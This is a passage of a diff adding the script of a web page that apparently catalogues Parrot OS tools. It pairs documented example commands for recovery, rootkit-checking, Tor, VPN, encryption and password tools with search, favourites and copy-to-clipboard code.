+'ddrescue':[['ddrescue /dev/sdb image.img rescue.log','image a failing drive with a log file'],['ddrescue -d /dev/sdb image.img rescue.log','use direct disk access, bypass the kernel cache'],['ddrescue -r3 /dev/sdb image.img rescue.log','retry bad sectors up to 3 times'],['ddrescue -n /dev/sdb image.img rescue.log','skip the slow scraping phase on a first pass']],
+'chkrootkit':[['chkrootkit','run all checks on the local system'],['chkrootkit -x','expert mode, show more raw details'],['chkrootkit -q','quiet mode, only show positive findings'],['chkrootkit -r /mnt/target','check a filesystem mounted elsewhere']],
+'rkhunter':[['rkhunter --check','run a full rootkit check'],['rkhunter --update',"update the tool's definitions"],['rkhunter --propupd','baseline current file properties as "known good"'],['rkhunter --check --sk','run without pausing for key presses'],['cat /var/log/rkhunter.log','review the results afterward']],
+'AnonSurf':[['anonsurf start','route all system traffic through Tor'],['anonsurf stop','return to normal networking'],['anonsurf status','check whether AnonSurf is currently active'],['anonsurf changeid','request a new Tor identity/circuit'],['anonsurf restart','restart the Tor routing']],
+'Tor':[['systemctl start tor','start the Tor daemon'],['torify curl http://example.com',"route a single command's traffic through Tor"],['curl --socks5 127.0.0.1:9050 http://example.com',"use Tor's local SOCKS proxy directly"],['systemctl status tor',"check the daemon's status"],['tor --version','check the installed Tor version']],
+'Tor Browser':[['torbrowser-launcher','install or launch Tor Browser'],['about:tor',"the browser's built-in status/check page"],['New Identity (toolbar menu)','clear state and get a new circuit'],['Security level settings','raise protection against scripts and fingerprinting']],
+'OnionShare':[['onionshare','launch the GUI'],['onionshare-cli --share file.txt','share a file from the command line'],['onionshare-cli --receive','set up a drop box others can upload to'],['onionshare-cli --website folder/','host a static website over Tor'],['onionshare-cli --chat','start a temporary onion chat room']],
+'I2P':[['i2prouter start','start the I2P router'],['i2prouter status','check whether the router is running'],['i2prouter stop','stop the router'],['http://127.0.0.1:7657','open the router console in a browser'],['i2prouter restart','restart the router']],
+'VeraCrypt':[['veracrypt','launch the GUI'],['veracrypt -t -c','create a new encrypted volume (text mode)'],['veracrypt volume.hc /mnt/veracrypt1','mount an existing volume'],['veracrypt -d','dismount all mounted VeraCrypt volumes'],['veracrypt --text --create volume.hc --size=1G --password=pass --encryption=AES --filesystem=ext4','fully scripted volume creation']],
+'BleachBit':[['bleachbit','launch the GUI'],['bleachbit --list','list all available cleaners'],['bleachbit --clean system.cache system.tmp','clean specific items from the CLI'],['bleachbit --preview system.cache','preview what would be deleted first'],['bleachbit --shred file.txt','securely delete a specific file']],
+'WireGuard':[['wg-quick up wg0','bring up a WireGuard tunnel from a config file'],['wg-quick down wg0','take the tunnel down'],['wg show','show current WireGuard interfaces and peers'],['wg genkey | tee private.key | wg pubkey > public.key','generate a new keypair'],['systemctl enable --now wg-quick@wg0','enable and start the tunnel at boot']],
+'OpenVPN':[['openvpn --config client.ovpn','connect using a client config file'],['systemctl start openvpn@client','start a configured connection as a service'],['openvpn --config client.ovpn --auth-user-pass creds.txt','connect with saved credentials'],['systemctl status openvpn@client','check connection status'],['ip addr show tun0','confirm the VPN interface came up']],
+'KeePassXC':[['keepassxc','launch the GUI'],['keepassxc-cli ls database.kdbx','list entries in a database from the CLI'],['keepassxc-cli show database.kdbx "Entry Name"',"show one entry's details"],['keepassxc-cli add database.kdbx "New Entry"','add an entry from the CLI'],['keepassxc-cli diceware -W 6','generate a diceware-style passphrase']]
+};
+
+const TOOLS=RAW.trim().split('\n').map(l=>{
+  const [n,c,d,p]=l.split('|');
+  const cmdList=(CMDS[n]||[]).map(pair=>pair[0]+' '+pair[1]).join(' ');
+  return{n,c,d,p:(p||n.toLowerCase()),cmdSearch:cmdList.toLowerCase()};
+});
+
+let q='',cat='all',favs=new Set(),openCards=new Set(),toastTimer=null;
+try{favs=new Set(JSON.parse(localStorage.getItem('parrot-favs')||'[]'))}catch(e){}
+
+const $=s=>document.querySelector(s);
+function saveFavs(){try{localStorage.setItem('parrot-favs',JSON.stringify([...favs]))}catch(e){}}
+function esc(s){return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#39;')}
+function showToast(msg){
+  const t=$('#toast');
+  if(!t)return;
+  t.textContent=msg;
+  t.classList.add('show');
+  clearTimeout(toastTimer);
+  toastTimer=setTimeout(()=>t.classList.remove('show'),1400);
+}
+
+function captureOpenState(){
+  openCards=new Set([...document.querySelectorAll('details.cmds[open]')].map(d=>d.dataset.tool));
+}
+
+function chips(){
+  $('#chips').innerHTML=[['all',['All']],['fav',['★ Saved']],...Object.entries(CATS)]
+    .map(([k,v])=>`<button type="button" class="chip${k===cat?' on':''}" data-c="${esc(k)}">${esc(v[0])}</button>`)
+    .join('');
+}
+
+function cmdsBlock(name){
+  const c=CMDS[name];
+  if(!c||!c.length)return '';
+  const isOpen=openCards.has(name)?' open':'';
+  return `<details class="cmds" data-tool="${esc(name)}"${isOpen}><summary>Example commands (${c.length})</summary><ul>${
+    c.map(p=>`<li data-cp="${esc(p[0])}"><code>${esc(p[0])}</code><span>${esc(p[1])}</span></li>`).join('')
+  }</ul></details>`;
+}
+
+function card(x){
+  const[l,h]=CATS[x.c]||['Other',180];
+  const isFav=favs.has(x.n);
+  return `<article class="card" style="--h:${h}"><div class="top"><h2>${esc(x.n)}</h2><button type="button" class="star${isFav?' on':''}" data-s="${esc(x.n)}" aria-pressed="${isFav}" aria-label="Save ${esc(x.n)}">★</button></div><p>${esc(x.d)}</p><div class="cmd"><code>sudo apt install ${esc(x.p)}</code><button type="button" data-p="${esc(x.p)}">Copy</button></div>${cmdsBlock(x.n)}<span class="tag">${esc(l)}</span></article>`;
+}
+
+function list(){
+  captureOpenState();
+  const t=q.toLowerCase();
+  $('#clearQ').classList.toggle('show',Boolean(q));
+  const r=TOOLS.filter(x=>{
+    const catOk=cat==='all'||(cat==='fav'?favs.has(x.n):x.c===cat);
+    if(!catOk)return false;
+    if(!t)return true;
+    const hay=(x.n+' '+x.p+' '+x.d+' '+(CATS[x.c]?CATS[x.c][0]:'')+' '+x.cmdSearch).toLowerCase();
+    return hay.includes(t);
+  });
+  $('#count').textContent=r.length+' of '+TOOLS.length+' tools';
+  $('#list').innerHTML=r.length?r.map(card).join(''):'<p class="empty">'+(cat==='fav'&&!q?'Tap ★ on a tool to save it here.':'No tools match. Try another word or category.')+'</p>';
+}
+
+async function copyText(t){
+  if(navigator.clipboard&&window.isSecureContext){
+    try{await navigator.clipboard.writeText(t);return true}catch(e){}
+  }
+  try{
+    const a=document.createElement('textarea');
+    a.value=t;a.setAttribute('readonly','');
+    a.style.position='fixed';a.style.top='0';a.style.left='0';a.style.opacity='0';
+    document.body.appendChild(a);
+    a.focus();a.select();
+    a.setSelectionRange(0,t.length);
+    const ok=document.execCommand('copy');
+    a.remove();
+    return ok;
+  }catch(e){return false}
+}
+
+document.addEventListener('click',async e=>{
+  const b=e.target.closest('button');
+  if(b){
+    if(b.id==='themeToggle'){
+      const cur=document.documentElement.getAttribute('data-theme');
+      const prefersDark=window.matchMedia('(prefers-color-scheme: dark)').matches;
+      const next=(cur==='dark'||(!cur&&prefersDark))?'light':'dark';
+      document.documentElement.setAttribute('data-theme',next);
+      b.textContent=next==='dark'?'Light':'Dark';
+      return;
+    }
+    if(b.id==='clearQ'){
+      $('#q').value='';q='';list();$('#q').focus();return;
+    }
+    if(b.dataset.c){cat=b.dataset.c;chips();list();return}
+    if(b.dataset.s){
+      const n=b.dataset.s;
+      favs.has(n)?favs.delete(n):favs.add(n);
+      saveFavs();list();
+      showToast(favs.has(n)?'Saved to ★':'Removed from ★');
+      return;
+    }
+    if(b.dataset.p){
+      const ok=await copyText('sudo apt install '+b.dataset.p);
+      const prev=b.textContent;
+      b.textContent=ok?'Copied':'Failed';
+      showToast(ok?'Copied install command':'Copy failed');
+      clearTimeout(b._t);
+      b._t=setTimeout(()=>{b.textContent=prev||'Copy'},1500);
+      return;
+    }
+  }
+  const li=e.target.closest('li[data-cp]');
+  if(li){
+    const ok=await copyText(li.dataset.cp);
+    if(ok){
+      li.classList.add('copied');
+      showToast('Copied command');
+      clearTimeout(li._t);
+      li._t=setTimeout(()=>li.classList.remove('copied'),1000);
+    }else{
+      showToast('Copy failed');
+    }
+  }
+});
+
+$('#q').addEventListener('input',e=>{q=e.target.value.trim();list()});
+$('#q').addEventListener('keydown',e=>{
+  if(e.key==='Escape'&&$('#q').value){$('#q').value='';q='';list()}
+});
+
+chips();
+list();
+</script>
+</body>
+</html>
